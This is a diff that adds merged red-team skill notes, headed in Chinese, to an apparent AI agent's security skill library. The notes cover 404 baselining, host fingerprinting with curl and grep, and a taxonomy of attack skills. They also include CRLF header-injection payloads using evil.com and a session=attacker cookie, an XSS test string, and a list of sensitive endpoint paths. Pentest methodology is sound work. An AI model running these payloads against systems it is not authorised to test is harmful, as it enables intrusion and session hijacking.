@@ -128,6 +128,109 @@ Get-ChildItem $LIB -Recurse -Filter SKILL.md | ForEach-Object { $_.Directory.Ful
 Select-String -Path "$LIB\*\*\SKILL.md" -Pattern '<KEYWORD>' | Select-Object -First 20 Path, LineNumber, Line
 ```
 
+### 补充：hunt-dispatch 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-dispatch/SKILL.md`（17700 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**step 0 — 404 baseline (ALL modes, mandatory, before any enumeration)**
+
+```bash
+for H in $HOSTS; do
+  # two independent bogus paths — if they agree, that IS the soft-404 signature
+  for P in /zzz-nope-12345 /qqq-other-98765; do
+    printf "%-34s %-20s " "$H" "$P"
+    curl -sk -m 12 -o /tmp/b -w "%{http_code} %{size_download} " "https://$H$P"
+    shasum /tmp/b | cut -c1-12
+  done
+done
+```
+
+**step 1 — fingerprint (red team only)**
+
+```bash
+HOSTS="$TARGET"
+if [ -f "recon/$TARGET/live-hosts.txt" ]; then
+  HOSTS=$(cat "recon/$TARGET/live-hosts.txt")
+fi
+for H in $HOSTS; do
+  echo "=== $H ==="
+  # -L follow redirects, -D - dump headers, -o body; cap body to keep context small
+  curl -sSL -m 12 -D - -o /tmp/fp_body "https://$H" 2>/dev/null | tr -d '\r'
+  # surface body-only platform markers
+  grep -aoE '__NEXT_DATA__|/_next/|VIEWSTATE|rO0[AB]|laravel_session|Ignition|Telescope|Whitelabel|/actuator|application/grpc|socket\.io|swagger|\.js\.map' \
+    /tmp/fp_body | sort -u
+done
+```
+
+**step 3 — taxonomy print (once, at session start)**
+
+```bash
+loaded for red team: {N} skills
+  mindset:    redteam-mindset
+  platform:   {fingerprint-matched skills (<=8, tier order), or "none detected"}
+  deferred:   {platform skills past the 8-cap, or omit line if none}
+  auth:       hunt-ato, hunt-auth-bypass, hunt-saml, hunt-oauth, hunt-mfa-bypass
+  inj:        hunt-rce, hunt-sqli, hunt-ssrf, hunt-file-upload
+  infra:      hunt-http-smuggling, hunt-cloud-misconfig
+  stack:      hunt-sharepoint, hunt-aspnet
+  ir:         mid-engagement-ir-detection
+```
+
+### 补充：hunt-misc 的可执行细节
+
+> 源卡 `hermes-skills/security/hunt-misc/SKILL.md`（25442 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Payload & Detection Patterns**
+
+```bash
+# Test CRLF in header values
+curl --max-time 30 --connect-timeout 10 -v "https://target.com/path" \
+  -H $'X-Custom: value\r\nInjected-Header: evil'
+
+# URL-encoded variant
+curl --max-time 30 --connect-timeout 10 -v "https://target.com/redirect?url=https://evil.com%0d%0aSet-Cookie:%20session=attacker"
+
+# Test in pitchfork/Rack apps — inject via query param reflected in Location header
+curl --max-time 30 --connect-timeout 10 -v "https://shop.[SHOPIFY_STORE]/login?return_to=%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<script>alert(1)</script>"
+```
+
+**Attack Surface Signals**
+
+```bash
+/admin/*/transfer
+/invitations/*
+/partners/*/accept
+/api/v*/repos/*/lfs/*
+/-/settings/integrations/sentry
+/api/v*/user/installations
+/hooks/pre-receive/*
+/reset-password?token=
+/auth/saml/callback
+/api/v*/packages/pypi/*
+```
+
+**Verification**
+
+```bash
+   grep -q "name: hunt-misc" SKILL.md && echo "PASS: skill frontmatter present" || echo "FAIL"
+   grep -q "revision_date:" SKILL.md && echo "PASS: revision date present" || echo "FAIL"
+```
+
+### 补充：pentest-execution 的可执行细节
+
+> 源卡 `hermes-skills/security/pentest-execution/SKILL.md`（23688 B）已并入本卡；以下是从该卡命令面提炼的可执行细节。
+
+**Validation & Confirmation**
+
+```bash
+GET /api/admin/users     (无 Cookie/Authorization) → 403 权限不足
+GET /api/admin/orders    → 403 权限不足
+GET /api/admin/settings  → 403 权限不足
+GET /api/admin/stats     → 403 权限不足
+GET /api/admin/accounts  → 403 权限不足
+GET /api/admin/recharge  → 200 + 数据          ← 就只有这条漏了
+```
+
 ## 四、升级路径表
 
 ### 补充：Phase Pipeline（阶段流水线，旧版 P0–P5）
